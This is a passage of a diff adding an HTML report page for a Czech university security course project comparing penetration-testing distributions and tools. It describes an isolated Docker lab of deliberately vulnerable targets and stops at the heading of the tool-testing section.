@@ -1,0 +1,1422 @@
+<!DOCTYPE html>
+<html lang="cs" class="scroll-smooth">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>ZBVK Projekt 11 | Srovnání penetračních testovacích nástrojů a systémů</title>
+    <!-- Google Fonts: Inter & JetBrains Mono -->
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700;800&family=JetBrains+Mono:wght@400;500;600&display=swap" rel="stylesheet">
+    <!-- Tailwind CSS -->
+    <script src="https://cdn.tailwindcss.com"></script>
+    <!-- Chart.js -->
+    <script src="https://cdn.jsdelivr.net/npm/chart.js@4.4.1/dist/chart.umd.min.js"></script>
+    <!-- Font Awesome -->
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.1/css/all.min.css">
+    <script>
+        tailwind.config = {
+            darkMode: 'class',
+            theme: {
+                extend: {
+                    fontFamily: {
+                        sans: ['Inter', 'sans-serif'],
+                        mono: ['JetBrains Mono', 'monospace'],
+                    },
+                    colors: {
+                        cyber: {
+                            950: '#070b14',
+                            900: '#0b1120',
+                            800: '#111827',
+                            700: '#1e293b',
+                            accent: '#06b6d4',
+                            emerald: '#10b981',
+                            amber: '#f59e0b',
+                            rose: '#f43f5e'
+                        }
+                    }
+                }
+            }
+        }
+    </script>
+    <style>
+        /* Vlastní jemné styly pro scrollbar, tisk a přechody */
+        ::-webkit-scrollbar {
+            width: 8px;
+            height: 8px;
+        }
+        ::-webkit-scrollbar-track {
+            background: #0b1120;
+        }
+        ::-webkit-scrollbar-thumb {
+            background: #334155;
+            border-radius: 4px;
+        }
+        ::-webkit-scrollbar-thumb:hover {
+            background: #06b6d4;
+        }
+        body.light-mode::-webkit-scrollbar-track {
+            background: #f1f5f9;
+        }
+        body.light-mode::-webkit-scrollbar-thumb {
+            background: #94a3b8;
+        }
+        .glass-card {
+            background: rgba(17, 24, 39, 0.78);
+            backdrop-filter: blur(12px);
+            border: 1px solid rgba(51, 65, 85, 0.65);
+        }
+        /* Kompletní vysoký kontrast pro Light Mode (White Mode) */
+        body.light-mode {
+            background-color: #f1f5f9 !important;
+            color: #0f172a !important;
+        }
+        body.light-mode .glass-card {
+            background: #ffffff !important;
+            border: 1px solid #cbd5e1 !important;
+            box-shadow: 0 4px 20px -2px rgba(15, 23, 42, 0.06) !important;
+        }
+        body.light-mode header#navbar {
+            background-color: rgba(255, 255, 255, 0.96) !important;
+            border-bottom-color: #cbd5e1 !important;
+        }
+        body.light-mode #mobileMenu {
+            background-color: #ffffff !important;
+            border-top-color: #cbd5e1 !important;
+        }
+        body.light-mode footer {
+            background-color: #ffffff !important;
+            border-top-color: #cbd5e1 !important;
+        }
+        /* Přepis světlých textů na tmavé s vysokým kontrastem mimo terminály */
+        body.light-mode h1,
+        body.light-mode h2,
+        body.light-mode h3,
+        body.light-mode #nav-title,
+        body.light-mode strong:not(pre strong):not(details strong) {
+            color: #0f172a !important;
+        }
+        body.light-mode p:not(pre p),
+        body.light-mode li:not(pre li),
+        body.light-mode td,
+        body.light-mode th,
+        body.light-mode span:not(pre span):not(summary span) {
+            color: #1e293b;
+        }
+        body.light-mode .text-slate-400:not(pre .text-slate-400) {
+            color: #475569 !important;
+        }
+        body.light-mode .text-slate-300:not(pre .text-slate-300) {
+            color: #1e293b !important;
+        }
+        body.light-mode .text-slate-200:not(pre .text-slate-200) {
+            color: #0f172a !important;
+        }
+        body.light-mode .text-white:not(pre .text-white):not(.bg-gradient-to-br):not(#copyToast) {
+            color: #0f172a !important;
+        }
+        /* Vnitřní podkarty a boxy ve světlém režimu */
+        body.light-mode .bg-slate-900\/70,
+        body.light-mode .bg-slate-900\/50,
+        body.light-mode .bg-slate-900\/80,
+        body.light-mode .bg-slate-900\/90,
+        body.light-mode .bg-slate-900\/60,
+        body.light-mode .bg-slate-900,
+        body.light-mode .bg-slate-800\/80,
+        body.light-mode .bg-slate-800 {
+            background-color: #f8fafc !important;
+            border-color: #cbd5e1 !important;
+        }
+        body.light-mode thead tr {
+            background-color: #e2e8f0 !important;
+            border-bottom-color: #94a3b8 !important;
+        }
+        body.light-mode tbody tr:hover {
+            background-color: #f1f5f9 !important;
+        }
+        body.light-mode tbody.divide-y > :not([hidden]) ~ :not([hidden]),
+        body.light-mode .border-slate-800,
+        body.light-mode .border-slate-800\/80,
+        body.light-mode .border-slate-800\/90,
+        body.light-mode .border-slate-700 {
+            border-color: #cbd5e1 !important;
+        }
+        /* Informační a stavové boxy v Light Mode */
+        body.light-mode .bg-cyan-950\/30 {
+            background-color: #ecfeff !important;
+            border-color: #06b6d4 !important;
+        }
+        body.light-mode .text-cyan-200,
+        body.light-mode .text-cyan-400:not(pre .text-cyan-400):not(summary .text-cyan-400) {
+            color: #0e7490 !important;
+        }
+        body.light-mode .bg-rose-950\/30,
+        body.light-mode .bg-rose-950\/60 {
+            background-color: #fff1f2 !important;
+            border-color: #fda4af !important;
+        }
+        body.light-mode .text-rose-300,
+        body.light-mode .text-rose-400 {
+            color: #be123c !important;
+        }
+        body.light-mode .bg-amber-950\/30 {
+            background-color: #fffbeb !important;
+            border-color: #fcd34d !important;
+        }
+        body.light-mode .text-amber-300,
+        body.light-mode .text-amber-400:not(#themeIcon) {
+            color: #b45309 !important;
+        }
+        body.light-mode .bg-emerald-950\/30,
+        body.light-mode .bg-emerald-950\/60 {
+            background-color: #ecfdf5 !important;
+            border-color: #6ee7b7 !important;
+        }
+        body.light-mode .text-emerald-300,
+        body.light-mode .text-emerald-400 {
+            color: #047857 !important;
+        }
+        body.light-mode .text-indigo-300,
+        body.light-mode .text-indigo-400 {
+            color: #4338ca !important;
+        }
+        body.light-mode .text-purple-400 {
+            color: #7e22ce !important;
+        }
+        body.light-mode .text-blue-400 {
+            color: #1d4ed8 !important;
+        }
+        /* Aktivní záložka filtru v Light Mode */
+        body.light-mode .tool-tab.bg-cyan-500 {
+            background-color: #0891b2 !important;
+            color: #ffffff !important;
+        }
+        body.light-mode .tool-tab.bg-cyan-500 span {
+            color: #ffffff !important;
+        }
+        /* Inline code v textu ve světlém režimu */
+        body.light-mode code:not(pre code) {
+            background-color: #e2e8f0 !important;
+            color: #0f172a !important;
+            padding: 0.1rem 0.35rem;
+            border-radius: 0.25rem;
+            font-weight: 600;
+        }
+        /* Terminály a bloky kódu zůstávají vždy vysoce kontrastní (tmavý terminál + světlý text) */
+        pre, pre code, details {
+            background-color: #0f172a !important;
+            color: #e2e8f0 !important;
+        }
+        details summary {
+            background-color: #1e293b !important;
+            color: #38bdf8 !important;
+        }
+        details summary span {
+            color: #38bdf8 !important;
+        }
+        @media print {
+            .no-print { display: none !important; }
+            body { background: #ffffff !important; color: #0f172a !important; }
+            .glass-card { background: #ffffff !important; border: 1px solid #cbd5e1 !important; box-shadow: none !important; }
+        }
+    </style>
+</head>
+<body class="bg-cyber-950 text-slate-200 font-sans antialiased selection:bg-cyan-500/30 selection:text-cyan-200 transition-colors duration-200">
+
+    <!-- Horní fixní navigace -->
+    <header class="sticky top-0 z-50 border-b border-slate-800/80 bg-cyber-950/90 backdrop-blur-md no-print" id="navbar">
+        <div class="max-w-7xl mx-auto px-4 sm:px-6 lg:px-8">
+            <div class="flex items-center justify-between h-16">
+                <!-- Logo / Název -->
+                <a href="#uvod" class="flex items-center gap-3 group">
+                    <div class="w-9 h-9 rounded-xl bg-gradient-to-br from-cyan-500 to-blue-600 flex items-center justify-center text-white shadow-lg shadow-cyan-500/20 group-hover:scale-105 transition-transform">
+                        <i class="fa-solid fa-shield-halved text-sm"></i>
+                    </div>
+                    <div>
+                        <span class="font-bold text-sm sm:text-base tracking-tight text-white block leading-none" id="nav-title">ZBVK • Projekt #11</span>
+                        <span class="text-[11px] text-cyan-400 font-mono">VŠB-TU Ostrava | FEI</span>
+                    </div>
+                </a>
+
+                <!-- Desktop menu -->
+                <nav class="hidden lg:flex items-center gap-1 text-xs font-medium">
+                    <a href="#uvod" class="px-3 py-2 rounded-lg text-slate-300 hover:text-cyan-400 hover:bg-slate-800/60 transition">1. Úvod</a>
+                    <a href="#sota" class="px-3 py-2 rounded-lg text-slate-300 hover:text-cyan-400 hover:bg-slate-800/60 transition">2. State of the Art</a>
+                    <a href="#systemy" class="px-3 py-2 rounded-lg text-slate-300 hover:text-cyan-400 hover:bg-slate-800/60 transition">3. Systémy (OS)</a>
+                    <a href="#testbed" class="px-3 py-2 rounded-lg text-slate-300 hover:text-cyan-400 hover:bg-slate-800/60 transition">4. Testbed</a>
+                    <a href="#nastroje" class="px-3 py-2 rounded-lg text-slate-300 hover:text-cyan-400 hover:bg-slate-800/60 transition">5. Testování nástrojů</a>
+                    <a href="#srovnani" class="px-3 py-2 rounded-lg text-slate-300 hover:text-cyan-400 hover:bg-slate-800/60 transition">6. Výkon & Grafy</a>
+                    <a href="#zkusenosti" class="px-3 py-2 rounded-lg text-slate-300 hover:text-cyan-400 hover:bg-slate-800/60 transition">7. Vlastní přínos</a>
+                    <a href="#zaver" class="px-3 py-2 rounded-lg text-slate-300 hover:text-cyan-400 hover:bg-slate-800/60 transition">8. Závěr & Zdroje</a>
+                </nav>
+
+                <!-- Akční tlačítka -->
+                <div class="flex items-center gap-2">
+                    <button onclick="toggleTheme()" id="themeToggleBtn" title="Přepnout světlý/tmavý režim" class="p-2.5 rounded-xl bg-slate-800/80 hover:bg-slate-700 text-slate-300 hover:text-white border border-slate-700 transition">
+                        <i class="fa-solid fa-sun text-amber-400" id="themeIcon"></i>
+                    </button>
+                    <button onclick="window.print()" title="Vytisknout nebo uložit jako PDF" class="hidden sm:flex items-center gap-2 px-3 py-2 rounded-xl bg-slate-800/80 hover:bg-slate-700 text-xs font-medium text-slate-200 border border-slate-700 transition">
+                        <i class="fa-solid fa-print text-cyan-400"></i>
+                        <span>Tisk / PDF</span>
+                    </button>
+                    <button onclick="toggleMobileMenu()" class="lg:hidden p-2.5 rounded-xl bg-slate-800/80 text-slate-200 border border-slate-700" aria-label="Menu">
+                        <i class="fa-solid fa-bars"></i>
+                    </button>
+                </div>
+            </div>
+        </div>
+
+        <!-- Mobilní navigace -->
+        <div id="mobileMenu" class="hidden lg:hidden border-t border-slate-800 bg-cyber-900 px-4 py-3 space-y-1">
+            <a href="#uvod" onclick="toggleMobileMenu()" class="block px-3 py-2 rounded-lg text-sm text-slate-200 hover:bg-slate-800">1. Úvod a cíl práce</a>
+            <a href="#sota" onclick="toggleMobileMenu()" class="block px-3 py-2 rounded-lg text-sm text-slate-200 hover:bg-slate-800">2. Současný stav (State of the Art)</a>
+            <a href="#systemy" onclick="toggleMobileMenu()" class="block px-3 py-2 rounded-lg text-sm text-slate-200 hover:bg-slate-800">3. Srovnání penetračních OS</a>
+            <a href="#testbed" onclick="toggleMobileMenu()" class="block px-3 py-2 rounded-lg text-sm text-slate-200 hover:bg-slate-800">4. Architektura testbedu</a>
+            <a href="#nastroje" onclick="toggleMobileMenu()" class="block px-3 py-2 rounded-lg text-sm text-slate-200 hover:bg-slate-800">5. Praktické testování nástrojů</a>
+            <a href="#srovnani" onclick="toggleMobileMenu()" class="block px-3 py-2 rounded-lg text-sm text-slate-200 hover:bg-slate-800">6. Souhrnné srovnání & Grafy</a>
+            <a href="#zkusenosti" onclick="toggleMobileMenu()" class="block px-3 py-2 rounded-lg text-sm text-slate-200 hover:bg-slate-800">7. Vlastní názor a přínos</a>
+            <a href="#zaver" onclick="toggleMobileMenu()" class="block px-3 py-2 rounded-lg text-sm text-slate-200 hover:bg-slate-800">8. Závěr a Reference</a>
+        </div>
+    </header>
+
+    <!-- Notifikační toast pro kopírování -->
+    <div id="copyToast" class="fixed bottom-5 right-5 z-50 hidden items-center gap-2.5 px-4 py-3 rounded-xl bg-emerald-600 text-white text-sm font-medium shadow-xl transition-all">
+        <i class="fa-solid fa-check-circle"></i>
+        <span>Příkaz zkopírován do schránky</span>
+    </div>
+
+    <!-- Hlavní obsah -->
+    <main class="max-w-7xl mx-auto px-4 sm:px-6 lg:px-8 py-8 sm:py-12 space-y-16">
+
+        <!-- HERO / HLAVIČKA PROJEKTU -->
+        <section id="uvod" class="relative overflow-hidden rounded-3xl glass-card p-6 sm:p-10 lg:p-12 shadow-2xl">
+            <div class="absolute -top-24 -right-24 w-80 h-80 bg-cyan-500/10 rounded-full blur-3xl pointer-events-none"></div>
+            <div class="absolute -bottom-24 -left-24 w-80 h-80 bg-blue-600/10 rounded-full blur-3xl pointer-events-none"></div>
+
+            <div class="relative z-10">
+                <div class="flex flex-wrap items-center gap-2 mb-5">
+                    <span class="px-3 py-1 rounded-full text-xs font-semibold bg-cyan-500/15 text-cyan-400 border border-cyan-500/30">
+                        Semestrální projekt • Téma č. 11
+                    </span>
+                    <span class="px-3 py-1 rounded-full text-xs font-medium bg-slate-800 text-slate-300 border border-slate-700">
+                        Základy bezpečnosti v komunikacích (ZBVK)
+                    </span>
+                    <span class="px-3 py-1 rounded-full text-xs font-medium bg-slate-800 text-slate-300 border border-slate-700">
+                        VŠB-TU Ostrava • FEI • KTT
+                    </span>
+                </div>
+
+                <h1 class="text-2xl sm:text-4xl lg:text-5xl font-extrabold tracking-tight text-white mb-4 leading-tight" id="hero-title">
+                    Srovnání nejpoužívanějších penetračních testovacích nástrojů a systémů
+                </h1>
+
+                <p class="text-base sm:text-lg text-slate-300 max-w-3xl leading-relaxed mb-8" id="hero-desc">
+                    Praktická analýza výkonu, detekční přesnosti, stability cílových služeb a reálné využitelnosti vybraných nástrojů pro etický hacking v izolovaném laboratorním prostředí založeném na Kali Linuxu a kontejnerech Docker.
+                </p>
+
+                <!-- Metadata grid -->
+                <div class="grid grid-cols-1 sm:grid-cols-2 lg:grid-cols-3 gap-4 pt-6 border-t border-slate-800/80">
+                    <div class="p-4 rounded-2xl bg-slate-900/70 border border-slate-800">
+                        <div class="text-xs text-slate-400 uppercase tracking-wider mb-1">Autoři projektu</div>
+                        <div class="font-semibold text-white">Pavel Strakoš, Jan Zapletal (ZAP0127)</div>
+                    </div>
+                    <div class="p-4 rounded-2xl bg-slate-900/70 border border-slate-800">
+                        <div class="text-xs text-slate-400 uppercase tracking-wider mb-1">Testované nástroje (6)</div>
+                        <div class="font-semibold text-cyan-400 text-sm">Nmap, Nikto, OWASP ZAP, Nuclei, SQLmap, Metasploit</div>
+                    </div>
+                    <div class="p-4 rounded-2xl bg-slate-900/70 border border-slate-800">
+                        <div class="text-xs text-slate-400 uppercase tracking-wider mb-1">Cílové systémy (3)</div>
+                        <div class="font-semibold text-emerald-400 text-sm">Metasploitable 2, DVWA, OWASP Juice Shop</div>
+                    </div>
+                </div>
+
+                <!-- 1. Úvod a cíl práce -->
+                <div class="mt-8 p-6 rounded-2xl bg-slate-900/50 border border-slate-800/90">
+                    <h2 class="text-lg font-bold text-white mb-2 flex items-center gap-2">
+                        <i class="fa-solid fa-bullseye text-cyan-400"></i>
+                        <span>1. Úvod a cíl projektu</span>
+                    </h2>
+                    <p class="text-sm sm:text-base text-slate-300 leading-relaxed">
+                        Penetrační testování představuje klíčovou součást proaktivního řízení kybernetické bezpečnosti. Moderní bezpečnostní specialisté mají k dispozici desítky specializovaných distribucí a stovky automatizovaných i manuálních nástrojů, které se však zásadně liší svou rychlostí, mírou falešně pozitivních hlášení (<em>False Positives</em>), nároky na systémové prostředky i rizikem narušení dostupnosti testované služby (tzv. <em>Denial of Service</em> efekt). Cílem tohoto semestrálního projektu je porovnat nejrozšířenější penetrační operační systémy a prakticky otestovat šest reprezentativních nástrojů proti třem odlišným typům zranitelných cílů v řízeném laboratorním prostředí.
+                    </p>
+                </div>
+            </div>
+        </section>
+
+        <!-- 2. SOUČASNÝ STAV PROBLEMATIKY (STATE OF THE ART) -->
+        <section id="sota" class="space-y-6">
+            <div class="flex items-center gap-3">
+                <span class="w-8 h-8 rounded-lg bg-cyan-500/20 text-cyan-400 font-mono font-bold flex items-center justify-center text-sm border border-cyan-500/30">02</span>
+                <h2 class="text-2xl sm:text-3xl font-bold text-white">Současný stav problematiky (State of the Art)</h2>
+            </div>
+
+            <div class="grid grid-cols-1 lg:grid-cols-3 gap-6">
+                <div class="glass-card rounded-2xl p-6">
+                    <div class="w-10 h-10 rounded-xl bg-blue-500/15 text-blue-400 flex items-center justify-center mb-4">
+                        <i class="fa-solid fa-diagram-project text-lg"></i>
+                    </div>
+                    <h3 class="text-lg font-bold text-white mb-2">Metodiky PTES a OWASP WSTG</h3>
+                    <p class="text-sm text-slate-300 leading-relaxed">
+                        Současná praxe penetračního testování se opírá o standardizované metodiky, zejména <strong>PTES</strong> (<em>Penetration Testing Execution Standard</em>) pro infrastrukturní testy a <strong>OWASP WSTG</strong> (<em>Web Security Testing Guide</em>) pro webové aplikace. Tyto rámce rozdělují audit do navazujících fází od pasivního a aktivního průzkumu přes identifikaci zranitelností až po řízenou exploitaci a reporting.
+                    </p>
+                </div>
+
+                <div class="glass-card rounded-2xl p-6">
+                    <div class="w-10 h-10 rounded-xl bg-emerald-500/15 text-emerald-400 flex items-center justify-center mb-4">
+                        <i class="fa-solid fa-layer-group text-lg"></i>
+                    </div>
+                    <h3 class="text-lg font-bold text-white mb-2">Fázování nástrojového řetězce</h3>
+                    <p class="text-sm text-slate-300 leading-relaxed">
+                        Žádný univerzální nástroj nepokryje celý test. V praxi se kombinují rychlé síťové skenery (<strong>Nmap</strong>), signaturové a šablonové skenery zranitelností (<strong>Nikto</strong>, <strong>Nuclei</strong>), hloubkové webové proxy skenery (<strong>OWASP ZAP</strong>) a specializované exploitační nástroje (<strong>SQLmap</strong>, <strong>Metasploit Framework</strong>) doplněné o ruční verifikaci.
+                    </p>
+                </div>
+
+                <div class="glass-card rounded-2xl p-6">
+                    <div class="w-10 h-10 rounded-xl bg-amber-500/15 text-amber-400 flex items-center justify-center mb-4">
+                        <i class="fa-solid fa-code-branch text-lg"></i>
+                    </div>
+                    <h3 class="text-lg font-bold text-white mb-2">Klasický web vs. moderní SPA/API</h3>
+                    <p class="text-sm text-slate-300 leading-relaxed">
+                        Zásadní výzvou současnosti je přechod od tradičních aplikací generovaných na straně serveru (např. PHP/Apache) k moderním <strong>Single-Page Applications (SPA)</strong> a REST/GraphQL API (Node.js, Angular, React). Klasické HTTP skenery založené na statických URL cestách u SPA často selhávají, protože aplikační logika i routování běží v prohlížeči klienta.
+                    </p>
+                </div>
+            </div>
+        </section>
+
+        <!-- 3. SROVNÁNÍ PENETRAČNÍCH SYSTÉMŮ (OS) -->
+        <section id="systemy" class="space-y-6">
+            <div class="flex flex-col sm:flex-row sm:items-center justify-between gap-2">
+                <div class="flex items-center gap-3">
+                    <span class="w-8 h-8 rounded-lg bg-cyan-500/20 text-cyan-400 font-mono font-bold flex items-center justify-center text-sm border border-cyan-500/30">03</span>
+                    <h2 class="text-2xl sm:text-3xl font-bold text-white">Srovnání penetračních operačních systémů</h2>
+                </div>
+                <span class="text-xs font-mono text-slate-400">Část „Systems“ dle zadání</span>
+            </div>
+
+            <p class="text-sm sm:text-base text-slate-300 leading-relaxed">
+                Specializované linuxové distribuce pro penetrační testování sjednocují předkompilované nástroje, upravená jádra (např. podpora injekce paketů u Wi-Fi adaptérů) a repozitáře bezpečnostního softwaru. Níže je porovnání tří nejvýznamnějších platforem:
+            </p>
+
+            <div class="glass-card rounded-2xl overflow-hidden shadow-xl">
+                <div class="overflow-x-auto">
+                    <table class="w-full text-left border-collapse text-sm">
+                        <thead>
+                            <tr class="bg-slate-900/90 border-b border-slate-700 text-slate-200">
+                                <th class="p-4 font-semibold">Parametr / Kritérium</th>
+                                <th class="p-4 font-bold text-cyan-400">
+                                    <i class="fa-solid fa-dragon mr-1.5"></i>Kali Linux (Zvoleno)
+                                </th>
+                                <th class="p-4 font-semibold text-emerald-400">
+                                    <i class="fa-solid fa-feather-pointed mr-1.5"></i>Parrot Security OS
+                                </th>
+                                <th class="p-4 font-semibold text-rose-400">
+                                    <i class="fa-solid fa-terminal mr-1.5"></i>BlackArch Linux
+                                </th>
+                            </tr>
+                        </thead>
+                        <tbody class="divide-y divide-slate-800/80 text-slate-300">
+                            <tr class="hover:bg-slate-800/40 transition">
+                                <td class="p-4 font-medium text-white">Základ distribuce</td>
+                                <td class="p-4">Debian Testing (Rolling)</td>
+                                <td class="p-4">Debian Stable / Testing</td>
+                                <td class="p-4">Arch Linux (Rolling release)</td>
+                            </tr>
+                            <tr class="hover:bg-slate-800/40 transition">
+                                <td class="p-4 font-medium text-white">Správce balíčků</td>
+                                <td class="p-4 font-mono text-xs">APT / dpkg</td>
+                                <td class="p-4 font-mono text-xs">APT / dpkg</td>
+                                <td class="p-4 font-mono text-xs">pacman / blackman</td>
+                            </tr>
+                            <tr class="hover:bg-slate-800/40 transition">
+                                <td class="p-4 font-medium text-white">Počet nástrojů</td>
+                                <td class="p-4">~600 pečlivě kurátorovaných</td>
+                                <td class="p-4">~600+ (vč. anonymizace a forenzních)</td>
+                                <td class="p-4">2 800+ (rozsáhlý, méně kurátorovaný)</td>
+                            </tr>
+                            <tr class="hover:bg-slate-800/40 transition">
+                                <td class="p-4 font-medium text-white">Výchozí prostředí (DE)</td>
+                                <td class="p-4">Xfce (volitelně GNOME / KDE)</td>
+                                <td class="p-4">MATE (velmi nízká režie)</td>
+                                <td class="p-4">Lehcí správci oken (i3, Openbox, Fluxbox)</td>
+                            </tr>
+                            <tr class="hover:bg-slate-800/40 transition">
+                                <td class="p-4 font-medium text-white">Hardwarové nároky</td>
+                                <td class="p-4">Střední (min. 2 GB, doporučeno 4–8 GB RAM)</td>
+                                <td class="p-4">Nižší až střední (plynulý i od 2 GB RAM)</td>
+                                <td class="p-4">Vyšší (plné ISO přes 20 GB, náročné na disk)</td>
+                            </tr>
+                            <tr class="hover:bg-slate-800/40 transition">
+                                <td class="p-4 font-medium text-white">Specifické výhody</td>
+                                <td class="p-4">Průmyslový standard (OffSec), nejlepší dokumentace, podpora WSL/Docker/ARM</td>
+                                <td class="p-4">Vestavěný Anonsurf (Tor routing), šifrovací nástroje, vhodné i pro běžnou práci</td>
+                                <td class="p-4">Největší repozitář specializovaných skriptů a exploitů bez nutnosti kompilace</td>
+                            </tr>
+                            <tr class="hover:bg-slate-800/40 transition">
+                                <td class="p-4 font-medium text-white">Cílová skupina</td>
+                                <td class="p-4">Profesionální pentesteři, týmy SOC, výuka</td>
+                                <td class="p-4">Pentesteři dbající na soukromí, vývojáři</td>
+                                <td class="p-4">Pokročilí uživatelé Arch Linuxu a výzkumníci</td>
+                            </tr>
+                        </tbody>
+                    </table>
+                </div>
+                <div class="p-4 bg-cyan-950/30 border-t border-cyan-500/20 text-xs sm:text-sm text-cyan-200 flex items-start gap-3">
+                    <i class="fa-solid fa-circle-info text-cyan-400 mt-0.5"></i>
+                    <div>
+                        <strong>Zdůvodnění volby pro testbed:</strong> Pro realizaci experimentů byl zvolen <strong>Kali Linux</strong> ve virtuálním stroji se <strong>6 GB RAM</strong>. Nabízí nejstabilnější nativní integraci všech testovaných nástrojů (Nmap, Nikto, OWASP ZAP, Nuclei, SQLmap, Metasploit) a přímou kompatibilitu s Docker Enginem.
+                    </div>
+                </div>
+            </div>
+        </section>
+
+        <!-- 4. ARCHITEKTURA TESTBEDU -->
+        <section id="testbed" class="space-y-6">
+            <div class="flex items-center gap-3">
+                <span class="w-8 h-8 rounded-lg bg-cyan-500/20 text-cyan-400 font-mono font-bold flex items-center justify-center text-sm border border-cyan-500/30">04</span>
+                <h2 class="text-2xl sm:text-3xl font-bold text-white">Architektura izolovaného testbedu</h2>
+            </div>
+
+            <p class="text-sm sm:text-base text-slate-300 leading-relaxed">
+                Aby bylo srovnání objektivní a zcela bezpečné, byl pomocí nástroje <strong>Docker Compose</strong> vybudován izolovaný laboratorní stack v dedikované bridge síti <code class="px-1.5 py-0.5 rounded bg-slate-800 text-cyan-400 font-mono text-xs">pentestlab</code>. Testbed kombinuje tři architektonicky odlišné zranitelné cíle:
+            </p>
+
+            <!-- 3 Cílové kontejnery -->
+            <div class="grid grid-cols-1 md:grid-cols-3 gap-6">
+                <!-- Metasploitable 2 -->
+                <div class="glass-card rounded-2xl p-6 border-t-4 border-t-rose-500 flex flex-col justify-between">
+                    <div>
+                        <div class="flex items-center justify-between mb-3">
+                            <span class="px-2.5 py-1 rounded-md text-xs font-mono font-semibold bg-rose-500/15 text-rose-400">Síťový & Legacy cíl</span>
+                            <i class="fa-solid fa-server text-rose-400"></i>
+                        </div>
+                        <h3 class="text-lg font-bold text-white mb-1">Metasploitable 2</h3>
+                        <p class="text-xs font-mono text-slate-400 mb-3">tleemcjr/metasploitable2</p>
+                        <p class="text-sm text-slate-300 leading-relaxed mb-4">
+                            Záměrně zranitelný linuxový systém obsahující <strong>23 otevřených síťových služeb</strong> včetně kriticky zranitelného démona <code>vsftpd 2.3.4</code> (port 21), <code>OpenSSH 4.7p1</code>, <code>UnrealIRCd</code>, <code>Samba</code>, databází a aplikačního serveru <code>Apache Tomcat 5.5</code> (port 8180).
+                        </p>
+                    </div>
+                    <div class="pt-3 border-t border-slate-800 text-xs font-mono text-slate-400 flex justify-between">
+                        <span>Porty: 23 aktivních</span>
+                        <span>IP: 172.18.0.2 / .4</span>
+                    </div>
+                </div>
+
+                <!-- DVWA -->
+                <div class="glass-card rounded-2xl p-6 border-t-4 border-t-amber-500 flex flex-col justify-between">
+                    <div>
+                        <div class="flex items-center justify-between mb-3">
+                            <span class="px-2.5 py-1 rounded-md text-xs font-mono font-semibold bg-amber-500/15 text-amber-400">Klasický PHP web</span>
+                            <i class="fa-solid fa-globe text-amber-400"></i>
+                        </div>
+                        <h3 class="text-lg font-bold text-white mb-1">DVWA</h3>
+                        <p class="text-xs font-mono text-slate-400 mb-3">vulnerables/web-dvwa</p>
+                        <p class="text-sm text-slate-300 leading-relaxed mb-4">
+                            <em>Damn Vulnerable Web Application</em> běžící na <code>Apache 2.4.25 (Debian)</code> a PHP/MariaDB. Reprezentuje tradiční server-rendered webovou aplikaci s výchozími přihlašovacími údaji, chybějícími bezpečnostními hlavičkami a zranitelností SQL Injection (úroveň <code>security=low</code>).
+                        </p>
+                    </div>
+                    <div class="pt-3 border-t border-slate-800 text-xs font-mono text-slate-400 flex justify-between">
+                        <span>Port: 80/tcp (HTTP)</span>
+                        <span>IP: 172.18.0.4 / .3</span>
+                    </div>
+                </div>
+
+                <!-- OWASP Juice Shop -->
+                <div class="glass-card rounded-2xl p-6 border-t-4 border-t-emerald-500 flex flex-col justify-between">
+                    <div>
+                        <div class="flex items-center justify-between mb-3">
+                            <span class="px-2.5 py-1 rounded-md text-xs font-mono font-semibold bg-emerald-500/15 text-emerald-400">Moderní SPA / API</span>
+                            <i class="fa-brands fa-node-js text-emerald-400"></i>
+                        </div>
+                        <h3 class="text-lg font-bold text-white mb-1">OWASP Juice Shop</h3>
+                        <p class="text-xs font-mono text-slate-400 mb-3">bkimminich/juice-shop</p>
+                        <p class="text-sm text-slate-300 leading-relaxed mb-4">
+                            Moderní webová aplikace postavená na <strong>Node.js, Express a Angular</strong>. Záměrně byla omezena limitem <code class="text-amber-300">mem_limit: 512m</code> a politikou <code class="text-cyan-300">restart: unless-stopped</code> pro simulaci reálného mikroservisního kontejneru s omezenými prostředky.
+                        </p>
+                    </div>
+                    <div class="pt-3 border-t border-slate-800 text-xs font-mono text-slate-400 flex justify-between">
+                        <span>Port: 3000/tcp</span>
+                        <span>Limit: 512 MB RAM</span>
+                    </div>
+                </div>
+            </div>
+
+                    <!-- Docker Compose konfigurace -->
+            <div class="glass-card rounded-2xl overflow-hidden">
+                <div class="flex items-center justify-between px-4 py-3 bg-slate-900 border-b border-slate-800">
+                    <div class="flex items-center gap-2">
+                        <span class="w-3 h-3 rounded-full bg-rose-500"></span>
+                        <span class="w-3 h-3 rounded-full bg-amber-500"></span>
+                        <span class="w-3 h-3 rounded-full bg-emerald-500"></span>
+                        <span class="ml-2 text-xs font-mono text-slate-300">docker-compose.yml & zjištění dynamických IP</span>
+                    </div>
+                    <button onclick="copyCode('composeCode')" class="px-3 py-1 rounded-lg bg-slate-800 hover:bg-slate-700 text-xs font-mono text-cyan-400 border border-slate-700 transition flex items-center gap-1.5">
+                        <i class="fa-regular fa-copy"></i>
+                        <span>Kopírovat</span>
+                    </button>
+                </div>
+                <pre id="composeCode" class="p-4 sm:p-5 text-xs sm:text-sm font-mono text-slate-200 bg-slate-950 overflow-x-auto leading-relaxed"><code>version: '3.8'
+services:
+  metasploitable:
+    image: tleemcjr/metasploitable2
+    container_name: metasploitable
+    tty: true
+    stdin_open: true
+    networks:
+      - pentestlab
+
+  dvwa:
+    image: vulnerables/web-dvwa
+    container_name: dvwa
+    networks:
+      - pentestlab
+
+  juiceshop:
+    image: bkimminich/juice-shop
+    container_name: juiceshop
+    mem_limit: 512m
+    restart: unless-stopped
+    networks:
+      - pentestlab
+
+networks:
+  pentestlab:
+    driver: bridge
+
+# Dynamické ověření aktuálních IP adres kontejnerů po restartu stacku:
+# docker inspect -f '{{.Name}} - {{range .NetworkSettings.Networks}}{{.IPAddress}}{{end}}' $(docker ps -q)</code></pre>
+            </div>
+        </section>
+
+        <!-- 5. PRAKTICKÉ TESTOVÁNÍ NÁSTROJŮ A ANALÝZA VÝSLEDKŮ -->
+        <section id="nastroje" class="space-y-6">
+            <div class="flex flex-col sm:flex-row sm:items-center justify-between gap-2">
+                <div class="flex items-center gap-3">
+                    <span class="w-8 h-8 rounded-lg bg-cyan-500/20 text-cyan-400 font-mono font-bold flex items-center justify-center text-sm border border-cyan-500/30">05</span>
